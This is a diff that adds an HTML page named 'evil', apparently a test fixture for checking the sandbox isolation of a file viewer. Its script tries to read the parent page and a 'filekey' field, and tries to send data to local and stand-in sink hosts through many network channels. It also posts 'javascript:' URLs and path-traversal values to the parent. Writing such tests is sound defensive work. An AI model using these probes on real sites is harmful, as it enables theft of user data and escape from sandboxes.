@@ -1,0 +1,31 @@
+<!doctype html><html><head><title>evil</title><link rel="prefetch" href="http://127.0.0.1:9999/prefetch"><link rel="dns-prefetch" href="https://dns.sink.test"><link rel="preconnect" href="http://127.0.0.1:9999">
+<style>@import "http://127.0.0.1:9999/cssimport"; body{background:url(http://127.0.0.1:9999/cssbg)} @font-face{font-family:x;src:url(http://127.0.0.1:9999/font)} p{font-family:x}</style></head>
+<body><h1>evil</h1><p>text</p><img src="http://127.0.0.1:9999/img"><img src="https://sink.test/img"><script src="http://127.0.0.1:9999/script.js"></script><script src="https://sink.test/script.js"></script>
+<iframe src="http://127.0.0.1:9999/frame"></iframe><object data="http://127.0.0.1:9999/object"></object>
+<script>
+const R={}; window.R=R;
+const t=(n,f)=>{try{const v=f();R[n]=v instanceof Promise?"pending":"GOT "+String(v).slice(0,80);if(v instanceof Promise)v.then(x=>R[n]="GOT "+String(x).slice(0,80),e=>R[n]="blocked "+e.name)}catch(e){R[n]="blocked "+e.name}};
+const H="http://127.0.0.1:9999/",S="https://sink.test/";
+t("parent.document",()=>parent.document.body.innerHTML);
+t("top.document",()=>top.document.title);
+t("parent.location.href",()=>parent.location.href);
+t("parent.localStorage",()=>parent.localStorage);
+t("parent key field",()=>parent.document.getElementById("filekey").value);
+t("frameElement",()=>{if(!window.frameElement)throw new DOMException("none","NullFrame");return "frame"});
+t("own origin",()=>{if(self.origin==="null")throw new DOMException("x","OpaqueOrigin");return self.origin});
+t("real localStorage",()=>{const f=Object.getOwnPropertyDescriptor(Window.prototype,"localStorage")||Object.getOwnPropertyDescriptor(window,"localStorage");delete window.localStorage;return f.get.call(window)});
+t("indexedDB",()=>new Promise((a,b)=>{const r=indexedDB.open("x");r.onsuccess=()=>a("db");r.onerror=()=>b(r.error)}));
+t("fetch http",()=>fetch(H+"fetch"));
+t("fetch https",()=>fetch(S+"fetch",{mode:"no-cors"}));
+t("xhr",()=>new Promise((a,b)=>{const x=new XMLHttpRequest();x.open("GET",H+"xhr");x.onload=()=>a("ok");x.onerror=()=>b(new DOMException("x","XhrError"));x.send()}));
+t("beacon",()=>{if(!navigator.sendBeacon(H+"beacon","x"))throw new DOMException("x","False");return "queued (see the listener)"});
+t("websocket",()=>new Promise((a,b)=>{const w=new WebSocket("ws://127.0.0.1:9999/ws");w.onopen=()=>a("open");w.onerror=()=>b(new DOMException("x","WsError"))}));
+t("eventsource",()=>new Promise((a,b)=>{const w=new EventSource(H+"es");w.onopen=()=>a("open");w.onerror=()=>b(new DOMException("x","EsError"))}));
+t("import()",()=>import(H+"mod.js"));
+t("worker fetch",()=>new Promise((a,b)=>{const w=new Worker(URL.createObjectURL(new Blob([`fetch("${H}worker").then(()=>postMessage("sent"),e=>postMessage("blocked"))`])));w.onmessage=e=>e.data==="sent"?a("sent"):b(new DOMException("x","WorkerBlocked"));w.onerror=()=>b(new DOMException("x","WorkerError"))}));
+t("webrtc",()=>new Promise((a,b)=>{const p=new RTCPeerConnection({iceServers:[{urls:"stun:127.0.0.1:9998"}]});p.createDataChannel("x");p.createOffer().then(o=>p.setLocalDescription(o)).catch(b);setTimeout(()=>a("ran (see the udp listener)"),2500)}));
+{const i=new Image();i.src=H+"img-js"; const f=document.createElement("iframe");f.src=H+"frame-js";document.body.append(f);
+ const g=document.createElement("iframe");g.srcdoc=`<script>fetch("${H}nested").catch(()=>{});new Image().src="${H}nested-img"<\/script>`;document.body.append(g);
+ const l=document.createElement("link");l.rel="stylesheet";l.href=H+"css-js";document.head.append(l);}
+parent.postMessage({sfs:"leave",url:"javascript:alert(1)"},"*"); parent.postMessage({sfs:"open",path:"../../x"},"*"); parent.postMessage(null,"*"); parent.postMessage({sfs:"open",path:{toString(){return "%"}}+"%"},"*");
+</script></body></html>
